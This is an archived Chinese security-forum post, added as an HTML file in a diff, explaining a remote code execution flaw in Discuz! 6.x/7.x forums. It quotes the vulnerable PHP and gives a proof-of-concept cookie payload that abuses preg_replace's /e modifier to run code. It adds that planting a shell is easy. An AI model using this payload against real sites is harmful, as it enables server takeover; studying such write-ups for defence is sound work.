@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Discuz! 6.x/7.x 版本 前台任意代码执行漏洞（献给6岁的T00ls）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Discuz! 6.x/7.x 版本 前台任意代码执行漏洞（献给6岁的T00ls）</h1>
+
+<div class="meta">
+
+作者：t00ls管理团队01
+
+<br>
+
+发布时间：2014-11-22 23:33:33
+
+<br>
+
+浏览：30889
+
+&nbsp;&nbsp;
+
+评论：272
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Discuz! 6.x/7.x 版本 前台任意代码执行漏洞（献给6岁的T00ls）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-11-22 23:33:33</span>
+<span class="meta_comments"><a href="articles-28573.html#comments">272</a></span>
+                        <span class="meta_author"><a href="members-profile-5872.html" title="t00ls管理团队01" rel="author" class="article-meta-data"><i class="fa fa-user"></i>t00ls管理团队01</a></span>
+                        <span class="meta_eyes">30889</span>
+                        <span class="meta_thumbs_up">13</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">注：<br>
+漏洞被发现好久好久了，至少80vul的文章已经发表四年多了。时间过去这么久，也没人提，以为这个版本也被人淡忘了。<br>
+既然在乌云里发布了，脚本漏洞本是T00ls的老本行，强身健体之本，焉有不发之理？<br>
+但是呢，还是想说一句：<font color="Red"><strong>挖漏洞不易，藏漏洞更不易；且暴且珍惜。</strong></font><br>
+<br>
+一、漏洞原理：<br>
+由于php5.3.x版本里php.ini的设置里request_order默认值为GP，导致Discuz! 6.x/7.x 全局变量防御绕过漏洞。<br>
+<br>
+include/global.func.php代码里：<div id="code0"><pre><code class="php">function daddslashes($string, $force = 0) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;!defined('MAGIC_QUOTES_GPC') &amp;&amp; define('MAGIC_QUOTES_GPC', get_magic_quotes_gpc());<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(!MAGIC_QUOTES_GPC || $force) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(is_array($string)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;foreach($string as $key =&gt; $val) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$string[$key] = daddslashes($val, $force);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$string = addslashes($string);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $string;<br>
+}</code></pre></div>include/common.inc.php里：<div id="code1"><pre><code class="php">foreach(array('_COOKIE', '_POST', '_GET') as $_request) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach($$_request as $_key =&gt; $_value) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $_key{0} != '_' &amp;&amp; $$_key = daddslashes($_value);//变量引入000111222<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+}</code></pre></div>模拟register_globals功能的代码,在GPC为off时会调用addslashes()函数处理变量值,但是如果直接使用$_GET/$_POST/$_COOKIE这样的变量,这个就不起作用了,然而dz的源码里直接使用$_GET/$_POST/$_COOKIE的地方很少,存在漏洞的地方更加少:(<br>
+<br>
+不过还有其他的绕过方法,在register_globals=on下通过提交GLOBALS变量就可以绕过上面的代码了.为了防止这种情况,dz中有如下代码:<div id="code2"><pre><code class="php">if (isset($_REQUEST['GLOBALS']) OR isset($_FILES['GLOBALS'])) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit('Request tainting attempted.');<br>
+}</code></pre></div>这样就没法提交GLOBALS变量了么？<br>
+<br>
+$_REQUEST这个超全局变量的值受php.ini中request_order的影响,在最新的php5.3.x系列中,request_order默认值为GP,也就是说默认配置下$_REQUEST只包含$_GET和$_POST,而不包括$_COOKIE,那么我们就可以通过COOKIE来提交GLOBALS变量了:)<br>
+<br>
+二、漏洞位置一<br>
+<br>
+[HIDE]<br>
+<br>
+三、漏洞位置二<br>
+<br>
+include/discuzcode.func.php<div id="code3"><pre><code class="php">function discuzcode($message, $smileyoff, $bbcodeoff, $htmlon = 0, $allowsmilies = 1, $allowbbcode = 1, $allowimgcode = 1, $allowhtml = 0, $jammer = 0, $parsetype = '0', $authorid = '0', $allowmediacode = '0', $pid = 0) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; global $discuzcodes, $credits, $tid, $discuz_uid, $highlight, $maxsmilies, $db, $tablepre, $hideattach, $allowattachurl;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($parsetype != 1 &amp;&amp; !$bbcodeoff &amp;&amp; $allowbbcode &amp;&amp; (strpos($message, '[ /code]') || strpos($message, '[ /CODE]')) !== FALSE) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $message = preg_replace("/\s?\[code\](.+?)\[\/code\]\s?/ies", "codedisp('\\1')", $message);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $msglower = strtolower($message);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //$htmlon = $htmlon &amp;&amp; $allowhtml ? 1 : 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!$htmlon) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $message = $jammer ? preg_replace("/\r\n|\n|\r/e", "jammer()", dhtmlspecialchars($message)) : dhtmlspecialchars($message);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!$smileyoff &amp;&amp; $allowsmilies &amp;&amp; !empty($GLOBALS['_DCACHE']['smilies']) &amp;&amp; is_array($GLOBALS['_DCACHE']['smilies'])) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!$discuzcodes['smiliesreplaced']) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach($GLOBALS['_DCACHE']['smilies']['replacearray'] AS $key =&gt; $smiley) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['_DCACHE']['smilies']['replacearray'][$key] = '&lt;img src="images/smilies/'.$GLOBALS['_DCACHE']['smileytypes'][$GLOBALS['_DCACHE']['smilies']['typearray'][$key]]['directory'].'/'.$smiley.'" smilieid="'.$key.'" border="0" alt="" /&gt;';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $discuzcodes['smiliesreplaced'] = 1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $message = preg_replace($GLOBALS['_DCACHE']['smilies']['searcharray'], $GLOBALS['_DCACHE']['smilies']['replacearray'], $message, $maxsmilies);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ......</code></pre></div>119行 ：<div id="code4"><pre><code class="php">$message = preg_replace($GLOBALS['_DCACHE']['smilies']['searcharray'], $GLOBALS['_DCACHE']['smilies']['replacearray'], $message, $maxsmilies);&nbsp;&nbsp;//让 preg_replace 加上/e 修正符，产生代码执行</code></pre></div>四、POC<br>
+<br>
+访问一个存在的帖子，需要访问的页面有表情。<br>
+例如：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F192.168.0.222%2Fbbs%2Fviewthread.php%3Ftid%3D12%26amp%3Bextra%3Dpage%253D1" target="_blank">http://192.168.0.222/bbs/viewthread.php?tid=12&amp;extra=page%3D1</a><br>
+然后刷新帖子，拦截数据包，cookie中添加<div id="code5"><pre><code class="php">GLOBALS[_DCACHE][smilies][searcharray]=/.*/eui; GLOBALS[_DCACHE][smilies][replacearray]=phpinfo();</code></pre></div>如有漏洞，即可看到效果.<br>
+写个shell 自然也不是问题了~<br>
+<br>
+参考：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1411/1411232121316afb1fac2c2397.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1411/1411232121316afb1fac2c2397.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/58/72_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5872.html"><span class="gif_starfall" style="color: #EE0CC1; text-shadow: 2px 2px 5px #EE960C; font-weight: 800;">t00ls管理团队01</span></a><span class="posts">878篇文章</span><span class="posts">2899篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证管理员，如需认证，请联系admin@t00ls.net" title="T00ls认证管理员，如需认证，请联系admin@t00ls.net"></span>
+        <p><span class="vcard author"><span class="fn">努力建设T00ls……努力建设T00ls……努力建设T00ls……</span></span></p>
+        <ul class="social_icons">
+            <a href="iamachaojiniubidehero" target="_blank"></a><li><a href="iamachaojiniubidehero" target="_blank"><img src="/images/share/ico_sina.gif" alt="iamachaojiniubidehero" style="vertical-align:text-top;"></a></li>                    </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
